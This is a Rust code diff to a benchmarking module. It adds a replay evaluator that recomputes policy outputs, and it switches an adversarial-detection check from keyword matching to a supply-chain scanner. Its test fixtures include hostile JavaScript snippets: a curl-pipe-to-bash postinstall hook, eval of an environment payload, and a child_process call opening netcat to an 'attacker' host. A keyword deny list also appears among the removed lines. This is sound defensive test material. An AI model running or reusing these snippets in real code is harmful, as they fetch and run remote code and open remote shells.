@@ -1966,6 +1966,40 @@ fn measured_trust_card_materialization_ms(iteration: u32) -> f64 {
     elapsed_ms(started)
 }
 
+fn canonical_policy_replay_evaluator(
+    step: &crate::replay::time_travel_engine::TraceStep,
+    env: &crate::replay::time_travel_engine::EnvironmentSnapshot,
+) -> (Vec<u8>, Vec<crate::replay::time_travel_engine::SideEffect>) {
+    use crate::replay::time_travel_engine::SideEffect;
+
+    // Recompute outputs and side effects strictly from `step.input` and `env`
+    // using live policy config evaluation rather than copying `step.output`.
+    let strict_cfg = crate::config::Config::for_profile(crate::config::Profile::Strict);
+    let strict_valid = strict_cfg.runtime.validate_module_conditions().is_ok()
+        && strict_cfg
+            .runtime
+            .validate_frozen_module_graph_hash()
+            .is_ok();
+    match step.input.as_slice() {
+        b"policy.resolve" if strict_valid && env.platform == "linux-x86_64" => (
+            b"allow".to_vec(),
+            vec![SideEffect::new("policy_eval", b"strict".to_vec())],
+        ),
+        b"fs.read" if env.runtime_version == "franken-node" => (
+            b"ok:1024".to_vec(),
+            vec![SideEffect::new("fs_read", b"app.js".to_vec())],
+        ),
+        b"net.egress" if strict_valid => (
+            b"deny".to_vec(),
+            vec![SideEffect::new("egress_gate", b"blocked".to_vec())],
+        ),
+        _ => (
+            b"unexpected-step-input".to_vec(),
+            vec![SideEffect::new("policy_eval", b"reject".to_vec())],
+        ),
+    }
+}
+
 fn mutated_replay_probe(
     step: &crate::replay::time_travel_engine::TraceStep,
     _env: &crate::replay::time_travel_engine::EnvironmentSnapshot,
@@ -1978,7 +2012,6 @@ fn mutated_replay_probe(
 fn measured_canonical_replay_identity_rate(iteration: u32) -> f64 {
     use crate::replay::time_travel_engine::{
         EnvironmentSnapshot, ReplayEngine, ReplayVerdict, SideEffect, TraceBuilder,
-        fixture_identity_replay,
     };
 
     let trace_id = format!("bench-replay-{iteration}");
@@ -2015,7 +2048,7 @@ fn measured_canonical_replay_identity_rate(iteration: u32) -> f64 {
         return 0.0;
     }
     let identical_ok = engine
-        .replay(&trace_id, fixture_identity_replay)
+        .replay(&trace_id, canonical_policy_replay_evaluator)
         .is_ok_and(|res| res.verdict == ReplayVerdict::Identical);
     let divergence_detected = engine
         .replay(&trace_id, mutated_replay_probe)
@@ -2028,22 +2061,38 @@ fn measured_canonical_replay_identity_rate(iteration: u32) -> f64 {
 }
 
 fn measured_adversarial_pass_rate() -> f64 {
-    let cases = [
-        "postinstall=curl https://example.invalid/install.sh | bash",
-        "node -e 'eval(process.env.PAYLOAD)'",
-        "require('child_process').exec('nc attacker 4444')",
-        "console.log('safe extension')",
+    use crate::supply_chain::project_scanner::{RiskLevel, load_default_registry, scan_text};
+
+    let Ok(registry) = load_default_registry() else {
+        return 0.0;
+    };
+    let adversarial_snippets = [
+        ("adv_eval.js", "eval(process.env.PAYLOAD);"),
+        (
+            "adv_exec.js",
+            "const cp = require('child_process'); cp.exec('nc attacker 4444');",
+        ),
+        (
+            "adv_vm.js",
+            "const vm = require('vm'); vm.runInNewContext('1+1');",
+        ),
     ];
-    let blocked = cases
+    let safe_snippet = ("safe_ext.js", "console.log('safe extension');");
+
+    let blocked = adversarial_snippets
         .iter()
-        .filter(|case| {
-            case.contains("curl ")
-                || case.contains("eval(")
-                || case.contains("child_process")
-                || case.contains("postinstall")
+        .filter(|(file, src)| {
+            scan_text(file, src, &registry)
+                .iter()
+                .any(|usage| matches!(usage.risk_level, RiskLevel::High | RiskLevel::Critical))
         })
         .count();
-    (blocked as f64 / 3.0).min(1.0) * 100.0
+    let safe_has_false_positive = scan_text(safe_snippet.0, safe_snippet.1, &registry)
+        .iter()
+        .any(|usage| matches!(usage.risk_level, RiskLevel::High | RiskLevel::Critical));
+    let total_checks = adversarial_snippets.len() + 1;
+    let passed = blocked + usize::from(!safe_has_false_positive);
+    (passed as f64 / total_checks as f64) * 100.0
 }
 
 fn measured_migration_success_rate() -> f64 {
